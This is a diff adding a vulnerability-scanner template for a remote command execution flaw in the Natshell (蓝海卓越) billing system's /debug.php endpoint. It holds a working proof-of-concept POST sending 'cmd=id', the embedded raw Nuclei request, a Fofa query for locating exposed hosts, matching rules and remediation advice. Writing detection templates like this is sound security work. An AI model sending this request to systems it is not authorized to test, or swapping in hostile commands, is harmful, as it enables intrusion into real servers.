@@ -1,0 +1,81 @@
+Id:
+VulnIde: 'vuln-Tss-0825-2'
+Name: '蓝海卓越计费管理系统/debug.php接口存在远程命令执行漏洞'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: POST
+    Url: '/debug.php?_t=1'
+    Headers: |-
+      Content-Type: application/x-www-form-urlencoded; charset=UTF-8
+    PostData: |-
+      cmd=id
+      max-redirects: 3
+      matchers-condition: and
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: regex
+    ResponseIndex: -1
+    Target: body
+    Condition: match
+    Content: '(?i)uid=\d+\([^)]{0,32}\)\s+gid=\d+\([^)]{0,32}\)'
+TestDepth: single-domain
+Verification: unverified
+Confidence: 65
+Author: TestSecScan
+CweId: 'CWE-78'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】蓝海卓越计费管理系统/debug.php接口存在远程命令执行漏洞
+
+  id: Natshell_debug_Command_execution
+
+  info:
+  name: Natshell_debug_Command_execution
+  author: HK
+  severity: high
+  description: 蓝海卓越计费管理系统/debug.php接口存在远程命令执行漏洞
+  metadata:
+  max-request: 1
+  Fofa-query: body="http://www.natshell.com"
+  verified: true
+
+  http:
+  - raw:
+  - |-
+  @timeout: 30s
+  POST /debug.php?_t=1 HTTP/1.1
+  Content-Type: application/x-www-form-urlencoded; charset=UTF-8
+  Host: {{Hostname}}
+  User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/125.0.0.0 Safari/537.36
+  X-Requested-With: XMLHttpRequest
+  Content-Length: 6
+
+  cmd=id
+
+  max-redirects: 3
+  matchers-condition: and
+  matchers:
+  - type: word
+  part: body
+  words:
+  - uid=
+
+
+
+
+  Natshell_debug_Command_execution.yaml
+  【判定依据】响应体出现 `id` 命令的完整输出结构 `uid=数字(用户名) gid=数字(组名)`——这是命令真的被执行并回显的硬证据。
+  【已知边界】已用正则限定到真实输出格式（裸 `uid=` 会被任意页面命中，故不用）；无回显的目标应改用反连（oob）类模版。
+  【语料来源】xsssql（xsssql/aid-18371）
+Solution: |-
+  禁止把用户输入拼接进命令执行函数（`system/exec/ProcessBuilder`）；使用参数数组形式调用、对输入做白名单校验；Web 进程降权运行。
+AddTime: 2026-09-20T00:00:00+08:00
+References: 'http://www.natshell.com'
+PocType: yaml
+PocNum: 1
+Hash: ""
